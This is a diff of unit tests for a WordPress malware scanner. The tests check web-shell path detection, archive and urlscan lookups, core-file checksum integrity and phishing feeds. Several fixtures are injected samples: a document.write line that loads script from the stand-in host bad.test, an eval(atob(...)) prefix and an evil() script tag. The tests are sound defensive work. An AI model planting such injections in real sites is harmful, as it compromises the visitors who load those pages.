@@ -15,7 +15,7 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from f35scan import fingerprints as fp
 from f35scan.cli import main
 from f35scan import spam
-from f35scan.reputation import Reputation
+from f35scan.reputation import RateLimiter, Reputation
 from f35scan.scanner import Http, Scanner, normalise_target
 
 PANEL = (
@@ -661,7 +661,7 @@ class WaybackTests(unittest.TestCase):
             return 503, None
 
         rep = Reputation(wayback=True, wayback_per_minute=60000, fetch=fetch)
-        rep.wayback_retry_wait = 0
+        rep.retry_wait = 0
         self.assertIsNone(rep.archived_urls("victim.test"))
         self.assertEqual(len(calls), 4)  # first try + 3 retries
         site = FakeSite({"/": (200, HOME)})
@@ -670,4 +670,234 @@ class WaybackTests(unittest.TestCase):
         finally:
             site.close()
         self.assertEqual(r.verdict, "clean")
-        self.assertEqual([(f.severity, f.kind) for f in r.findings], [("info", "wayback")])
+        self.assertEqual([(f.severity, f.kind) for f in r.findings], [("info", "address_lookup")])
+
+
+class HarvestTests(unittest.TestCase):
+    def test_php_error_on_page_names_live_shell(self):
+        err = (b"<br /><b>Fatal error</b>: Uncaught Error in "
+               b"/home/site/public_html" + SHELL_DIR.encode() + b"/index.php on line 1<br />"
+               b"called from /home/site/public_html" + SHELL_DIR.encode() + b"/m.php")
+        site = FakeSite({"/": (200, HOME), "/wp-content/mu-plugins/sso-loader.php": (500, err),
+                         f"{SHELL_DIR}/m.php": (200, PANEL)})
+        try:
+            r = scanner().scan(site.host)
+        finally:
+            site.close()
+        self.assertEqual(r.verdict, "infected")
+        hits = [f for f in r.findings if f.kind == "page_kit_path"]
+        self.assertTrue(any(f.severity == "malware" and "PHP error" in f.detail for f in hits))
+
+    def test_link_to_kit_folder_on_homepage(self):
+        home = HOME.replace(b"Welcome", f'<a href="/wp-content/qwxmzpl/tnvbrke/hjdslao/x.php">x</a>'.encode())
+        site = FakeSite({"/": (200, home)})
+        try:
+            r = scanner().scan(site.host)
+        finally:
+            site.close()
+        self.assertEqual(r.verdict, "suspicious")
+        self.assertEqual([(f.severity, f.kind) for f in r.findings], [("suspicious", "page_kit_path")])
+
+    def test_plain_wordpress_paths_ignored(self):
+        home = HOME.replace(b"Welcome", b'<script src="/wp-content/plugins/akismet/classes/a.php"></script>'
+                                        b"Warning in /home/s/public_html/wp-content/themes/astra/functions.php")
+        site = FakeSite({"/": (200, home)})
+        try:
+            r = scanner().scan(site.host)
+        finally:
+            site.close()
+        self.assertEqual((r.verdict, r.findings), ("clean", []))
+
+
+class AddressSourceTests(unittest.TestCase):
+    def test_urlscan_domain_search(self):
+        calls = []
+
+        def fetch(method, url, headers=None, body=None, timeout=30.0):
+            calls.append(url)
+            return 200, {"results": [
+                {"page": {"url": f"https://victim.test{SHELL_DIR}/m.php", "title": "victim.test - F35 Manager",
+                          "status": 200}, "task": {"url": f"https://victim.test{SHELL_DIR}/m.php",
+                                                   "time": "2026-11-30T10:00:00Z"}},
+                {"page": {"url": "https://victim.test/about/", "title": "About"}, "task": {}},
+            ]}
+
+        got = Reputation(urlscan_domains=True, fetch=fetch).urlscan_urls("victim.test")
+        self.assertIn("domain%3Avictim.test", calls[0])
+        self.assertEqual([(c["kind"], c["titled"], c["timestamp"]) for c in got], [("shell", True, "20261130")])
+
+    def test_commoncrawl(self):
+        texts = {}
+
+        def fetch(method, url, headers=None, body=None, timeout=30.0):
+            return 200, [{"cdx-api": "https://cc.test/A-index"}, {"cdx-api": "https://cc.test/B-index"},
+                         {"cdx-api": "https://cc.test/C-index"}]
+
+        def fetch_text(url, timeout=30.0):
+            texts[url.split("?")[0]] = url
+            if url.startswith("https://cc.test/A-index"):
+                return 200, (f'{{"url": "https://victim.test{SHELL_DIR}/m.php", "timestamp": "20261107", "status": "404"}}\n'
+                             '{"url": "https://victim.test/", "timestamp": "20261107", "status": "200"}\n')
+            return 404, None  # "No Captures found"
+
+        rep = Reputation(commoncrawl=True, fetch=fetch, fetch_text=fetch_text)
+        rep._cc_limit = RateLimiter(60000)
+        got = rep.commoncrawl_urls("victim.test")
+        self.assertEqual(sorted(texts), ["https://cc.test/A-index", "https://cc.test/B-index"])  # newest 2
+        self.assertEqual([c["kind"] for c in got], ["shell"])
+
+    def test_commoncrawl_all_failing_is_none(self):
+        rep = Reputation(commoncrawl=True, fetch=lambda *a, **k: (200, [{"cdx-api": "https://cc.test/A"}]),
+                         fetch_text=lambda url, timeout=30.0: (502, None))
+        rep.retry_wait = 0
+        rep._cc_limit = RateLimiter(60000)
+        self.assertIsNone(rep.commoncrawl_urls("victim.test"))
+
+    def test_urlscan_titled_panel_gone_is_suspicious(self):
+        site = FakeSite({"/": (200, HOME)})
+
+        def fetch(method, url, headers=None, body=None, timeout=30.0):
+            return 200, {"results": [{"page": {"url": f"http://{site.host}{SHELL_DIR}/m.php",
+                                               "title": "x - F35 Manager"},
+                                      "task": {"time": "2026-11-30T10:00:00Z"}}]}
+        try:
+            rep = Reputation(urlscan_domains=True, fetch=fetch)
+            r = Scanner(http=Http(timeout=3), schemes=("http",), reputation=rep).scan(site.host)
+        finally:
+            site.close()
+        self.assertEqual(r.verdict, "suspicious")
+        self.assertEqual([f.kind for f in r.findings], ["urlscan_f35"])
+        self.assertIn("2026-11-30", r.findings[0].detail)
+
+    def test_new_lookups_on_by_default_in_cli(self):
+        from f35scan import cli
+        with mock.patch.dict("os.environ", {}, clear=False) as env, mock.patch.object(Reputation, "prepare"):
+            for k in ("F35SCAN_URLSCAN_DOMAINS", "F35SCAN_COMMONCRAWL"):
+                env.pop(k, None)
+            err = io.StringIO()
+            with mock.patch("sys.stderr", err):
+                rep = cli._build_reputation(["a.test"], None)
+            self.assertTrue(rep.use_urlscan_domains and rep.use_commoncrawl)
+            self.assertIn("commoncrawl.org", err.getvalue())
+            env["F35SCAN_URLSCAN_DOMAINS"] = env["F35SCAN_COMMONCRAWL"] = "0"
+            with mock.patch("sys.stderr", io.StringIO()):
+                rep = cli._build_reputation(["a.test"], None)
+            self.assertFalse(rep.use_urlscan_domains or rep.use_commoncrawl)
+
+
+import hashlib as _hashlib
+
+JQ = b"/*! jQuery v3.7.1 */!function(e){return e}(window);\n"
+MIGRATE = b"/*! jQuery Migrate v3.4.1 */!function(){}();\n"
+PLUGIN_JS = b"(function(){console.log('form');})();\n"
+
+
+def _md5(b):
+    return _hashlib.md5(b).hexdigest()
+
+
+def fake_integrity():
+    from f35scan.wpintegrity import WpIntegrity
+
+    def fetch(method, url, headers=None, body=None, timeout=30.0):
+        if "core/checksums" in url and "version=6.7.1" in url:
+            return 200, {"checksums": {"wp-includes/js/jquery/jquery.min.js": _md5(JQ),
+                                       "wp-includes/js/jquery/jquery-migrate.min.js": _md5(MIGRATE)}}
+        if "plugin-checksums/contact-form/2.1.json" in url:
+            return 200, {"files": {"js/form.js": {"md5": _md5(PLUGIN_JS)}, "js/other.js": {"md5": ["x", "y"]}}}
+        return 404, None
+
+    def fetch_bytes(url, timeout=30.0):
+        if url.endswith("jquery.min.js"):
+            return 200, JQ
+        if url.endswith("form.js"):
+            return 200, PLUGIN_JS
+        return 404, None
+
+    return WpIntegrity(fetch=fetch, fetch_bytes=fetch_bytes)
+
+
+WP_HOME = (b'<html><head><meta name="generator" content="WordPress 6.7.1" />'
+           b'<script src="/wp-includes/js/jquery/jquery.min.js?ver=3.7.1"></script>'
+           b'<script src="/wp-content/plugins/contact-form/js/form.js?ver=2.1"></script>'
+           b"<title>Example Site</title></head><body>Welcome</body></html>")
+
+
+class IntegrityTests(unittest.TestCase):
+    def scan(self, routes):
+        site = FakeSite(routes)
+        try:
+            return Scanner(http=Http(timeout=3), schemes=("http",), integrity=fake_integrity()).scan(site.host)
+        finally:
+            site.close()
+
+    def test_injected(self):
+        from f35scan.wpintegrity import injected
+        self.assertEqual(injected(JQ + b"\n<script>evil()</script>", JQ), b"<script>evil()</script>")
+        self.assertEqual(injected(b"var a=1;" + JQ, JQ), b"var a=1;")
+        self.assertIsNone(injected(JQ, JQ))
+        self.assertIsNone(injected(b"minified differently", JQ))
+
+    def test_clean_files(self):
+        r = self.scan({"/": (200, WP_HOME), "/wp-includes/js/jquery/jquery.min.js": (200, JQ),
+                       "/wp-includes/js/jquery/jquery-migrate.min.js": (200, MIGRATE),
+                       "/wp-content/plugins/contact-form/js/form.js": (200, PLUGIN_JS)})
+        self.assertEqual((r.verdict, r.findings), ("clean", []))
+
+    def test_injected_core_file_is_malware(self):
+        r = self.scan({"/": (200, WP_HOME),
+                       "/wp-includes/js/jquery/jquery.min.js": (200, JQ + b'document.write("<script src=//bad.test>")'),
+                       "/wp-includes/js/jquery/jquery-migrate.min.js": (200, MIGRATE)})
+        self.assertEqual(r.verdict, "compromised")
+        f = [f for f in r.findings if f.kind == "modified_file"]
+        self.assertEqual(len(f), 1)
+        self.assertEqual(f[0].severity, "malware")
+        self.assertIn("bad.test", f[0].detail)
+
+    def test_rewritten_file_is_info_only(self):
+        r = self.scan({"/": (200, WP_HOME), "/wp-includes/js/jquery/jquery.min.js": (200, b"/*min*/x"),
+                       "/wp-includes/js/jquery/jquery-migrate.min.js": (200, MIGRATE)})
+        self.assertEqual(r.verdict, "clean")
+        self.assertEqual([(f.severity, f.kind) for f in r.findings], [("info", "modified_file")])
+
+    def test_wrong_version_not_judged(self):
+        r = self.scan({"/": (200, WP_HOME), "/wp-includes/js/jquery/jquery.min.js": (200, b"other"),
+                       "/wp-includes/js/jquery/jquery-migrate.min.js": (200, b"other too")})
+        self.assertEqual((r.verdict, r.findings), ("clean", []))
+
+    def test_injected_plugin_file(self):
+        r = self.scan({"/": (200, WP_HOME), "/wp-includes/js/jquery/jquery.min.js": (200, JQ),
+                       "/wp-content/plugins/contact-form/js/form.js": (200, b"eval(atob('x'));" + PLUGIN_JS)})
+        # one plugin file only, and it's modified: no file proves the version, so it isn't judged
+        self.assertEqual((r.verdict, r.findings), ("clean", []))
+
+    def test_version_from_feed(self):
+        home = WP_HOME.replace(b'<meta name="generator" content="WordPress 6.7.1" />', b"")
+        r = self.scan({"/": (200, home), "/feed/": (200, b"<rss><generator>https://wordpress.org/?v=6.7.1</generator></rss>"),
+                       "/wp-includes/js/jquery/jquery.min.js": (200, JQ + b";evil()"),
+                       "/wp-includes/js/jquery/jquery-migrate.min.js": (200, MIGRATE)})
+        self.assertEqual(r.verdict, "compromised")
+
+
+class FeedTests(unittest.TestCase):
+    def test_openphish_match(self):
+        feed = "https://victim.test/wp-content/x/login.html\nhttps://other.test/a\n"
+        rep = Reputation(openphish=True, fetch_text=lambda url, timeout=30.0: (200, feed))
+        rep.load_openphish()
+        got = rep.findings_for("www.victim.test")
+        self.assertEqual([(f.severity, f.kind) for f in got], [("malware", "openphish")])
+        self.assertEqual(rep.findings_for("clean.test"), [])
+
+    def test_internetdb(self):
+        data = {"ports": [22, 80, 443, 2083], "vulns": ["CVE-2023-1", "CVE-2024-2"], "cpes": [], "tags": []}
+        rep = Reputation(internetdb=True, resolve=lambda h: "203.0.113.5",
+                         fetch=lambda m, u, *a, **k: (200, data) if u.endswith("203.0.113.5") else (404, None))
+        f = rep.findings_for("victim.test")
+        self.assertEqual([(x.severity, x.kind) for x in f], [("info", "internetdb")])
+        self.assertIn("2083", f[0].detail)
+        self.assertIn("2 known vulnerabilities", f[0].detail)
+
+    def test_internetdb_skips_cdn(self):
+        data = {"ports": [80, 443], "vulns": [], "cpes": ["cpe:/a:cloudflare:cloudflare"], "tags": ["cdn"]}
+        rep = Reputation(internetdb=True, resolve=lambda h: "104.16.0.1", fetch=lambda *a, **k: (200, data))
+        self.assertEqual(rep.findings_for("victim.test"), [])
